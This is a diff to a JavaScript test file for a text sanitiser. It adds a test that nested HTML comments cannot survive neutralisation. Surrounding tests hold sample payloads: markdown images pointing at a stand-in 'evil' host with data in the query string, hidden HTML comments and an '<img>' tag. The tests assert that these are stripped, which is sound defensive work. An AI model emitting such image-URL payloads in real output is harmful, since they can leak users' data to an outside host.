@@ -207,6 +207,11 @@ t("published text is neutralised", () => {
   const r = neutralise("See ![x][leak] and ![leak] and !![y][leak]\n\n[leak]: https://evil/p.png?d=abc\n");
   assert.ok(!r.includes("!["), r);
 });
+t("nested HTML comments cannot survive neutralise", () => {
+  const n = neutralise("a<!<!---->-- hidden -->b <!-- x --> c");
+  assert.ok(!n.includes("<!--") && !n.includes("hidden"), n);
+  assert.equal(neutralise("x <!-- y --> z"), "x  z");
+});
 t("problems posted in a comment are cleaned", () => {
   const p = safeProblem('package.json: the key "![x](https://evil/p.png?d=abc)" appears twice. cc @someone ![y][r] <img src=x> fixes #3');
   assert.ok(!p.includes("![") && !p.includes("evil/p.png") && !p.includes("<img") && !/@someone/.test(p) && !/#3/.test(p), p);
